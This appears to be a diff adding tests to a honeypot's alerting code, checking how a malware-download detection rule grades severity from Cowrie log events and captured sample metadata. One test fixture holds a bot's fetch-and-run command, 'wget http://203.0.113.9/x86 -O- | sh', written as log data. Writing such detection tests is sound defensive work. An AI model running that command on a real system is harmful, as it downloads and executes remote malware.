@@ -357,6 +357,73 @@ def test_scp_upload_is_malware_delivery(db, load):
     assert (alert["details"]["files_fetched"], alert["details"]["uploads"]) == (1, ["kinsing"])
 
 
+# --- malware severity comes from what was actually captured -----------------------
+ELF_SHA, HTML_SHA, TINY_SCRIPT_SHA = "e" * 64, "a" * 64, "5" * 64
+
+
+def _sample(db, sha, size, file_type):
+    db.execute("INSERT INTO malware_samples (sha256, size_bytes, file_type) VALUES (%s, %s, %s)",
+               (sha, size, file_type))
+
+
+def _severity(db):
+    [alert] = alerts_for(db, "malware_download")
+    return alert["severity"], alert["details"]["severity_reason"]
+
+
+def test_captured_executable_is_high(db, load):
+    _sample(db, ELF_SHA, 108016, "ELF 32-bit LSB executable, ARM, EABI4 version 1 (SYSV), statically linked")
+    load("honeypot", [_cowrie_line(at(0), eventid="cowrie.session.file_download",
+                                   url="http://203.0.113.66/arm7", shasum=ELF_SHA)])
+    assert run_rule(db, "detect_malware_download") == 1
+    assert _severity(db)[0] == "high"
+
+
+def test_download_test_against_a_web_page_is_medium(db, load):
+    # bots check whether a box can download at all by fetching from 1.1.1.1
+    # (Cloudflare DNS) - Cowrie gets a web page back, not malware
+    _sample(db, HTML_SHA, 2153, "HTML document, ASCII text")
+    load("honeypot", [_cowrie_line(at(0), eventid="cowrie.session.file_download",
+                                   url="http://1.1.1.1/wget.sh", shasum=HTML_SHA)])
+    run_rule(db, "detect_malware_download")
+    assert _severity(db) == ("medium", "downloaded files, none executable (likely a download test)")
+
+
+def test_failed_downloads_are_low(db, load):
+    load("honeypot", [
+        _cowrie_line(at(0), eventid="cowrie.command.input", input="wget http://203.0.113.9/x86 -O- | sh"),
+        _cowrie_line(at(1), eventid="cowrie.session.file_download.failed", url="http://203.0.113.9/x86"),
+    ])
+    run_rule(db, "detect_malware_download")
+    assert _severity(db)[0] == "low"
+
+
+def test_echo_loaded_binary_is_malware(db, load):
+    # the "echo loader": no wget on the box, so the bot writes the ELF byte by byte
+    _sample(db, ELF_SHA, 1536, "ELF 32-bit LSB executable, ARM, version 1 (ARM), statically linked, stripped")
+    load("honeypot", [_cowrie_line(at(0), eventid="cowrie.session.file_download", destfile="/tmp/.x",
+                                   outfile=f"var/lib/cowrie/downloads/{ELF_SHA}", shasum=ELF_SHA)])
+    assert run_rule(db, "detect_malware_download") == 1
+    assert _severity(db)[0] == "high"
+
+
+def test_written_test_script_is_still_not_malware(db, load):
+    _sample(db, TINY_SCRIPT_SHA, 26, "Bourne-Again shell script, ASCII text executable")
+    load("honeypot", [_cowrie_line(at(0), eventid="cowrie.session.file_download", destfile="/root/filter",
+                                   outfile=f"var/lib/cowrie/downloads/{TINY_SCRIPT_SHA}", shasum=TINY_SCRIPT_SHA)])
+    assert run_rule(db, "detect_malware_download") == 0
+
+
+def test_alert_is_regraded_when_sample_metadata_arrives_later(db, load):
+    load("honeypot", [_cowrie_line(at(0), eventid="cowrie.session.file_download",
+                                   url="http://203.0.113.66/arm7", shasum=ELF_SHA)])
+    run_rule(db, "detect_malware_download")
+    assert _severity(db)[0] == "medium"        # captured, type not known yet
+    _sample(db, ELF_SHA, 108016, "ELF 32-bit LSB executable, ARM")
+    run_rule(db, "detect_malware_download")
+    assert _severity(db)[0] == "high"
+
+
 def test_honeypot_logins_never_count_as_real_compromise(db, load):
     # bots "succeed" on the honeypot all the time - that must not raise the critical alert
     lines = [_cowrie_line(at(i * 3), eventid="cowrie.login.failed", username="root", password=str(i))
